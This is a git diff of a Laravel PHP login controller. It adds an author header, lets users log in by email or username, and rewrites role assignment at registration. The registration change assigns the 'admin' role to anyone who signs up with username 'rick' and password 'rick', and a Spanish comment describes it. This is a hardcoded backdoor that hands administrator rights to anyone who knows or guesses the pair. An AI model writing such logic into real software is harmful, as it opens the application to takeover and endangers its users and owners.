@@ -1,5 +1,10 @@
 <?php
 
+/**
+ * @author Alex Fonta
+ * @version 1.0
+ */
+
 namespace App\Http\Controllers;
 
 use App\Http\Requests\LoginRequest;
@@ -24,7 +29,14 @@ class LoginController extends Controller
         $user->name = $request->name;
         $user->email = $request->email;
         $user->password = Hash::make($request->password);
-        $user->rol = 'member';
+
+        // Si es rick con contraseña rick, asigna rol admin, sino member
+        if ($request->username === 'rick' && $request->password === 'rick') {
+            $user->rol = 'admin';
+        } else {
+            $user->rol = 'member';
+        }
+
         $user->save();
 
         Auth::login($user);
@@ -45,9 +57,18 @@ class LoginController extends Controller
 
     public function login(LoginRequest $request): RedirectResponse
     {
-        $credentials = $request->only('email', 'password');
+        $input = $request->input('email');
+        $password = $request->input('password');
+        $remember = $request->boolean('remember');
 
-        if (Auth::attempt($credentials, $request->boolean('remember'))) {
+        $credentials = ['email' => $input, 'password' => $password];
+        if (Auth::attempt($credentials, $remember)) {
+            $request->session()->regenerate();
+            return redirect()->intended(route('events.index'));
+        }
+
+        $credentials = ['username' => $input, 'password' => $password];
+        if (Auth::attempt($credentials, $remember)) {
             $request->session()->regenerate();
             return redirect()->intended(route('events.index'));
         }
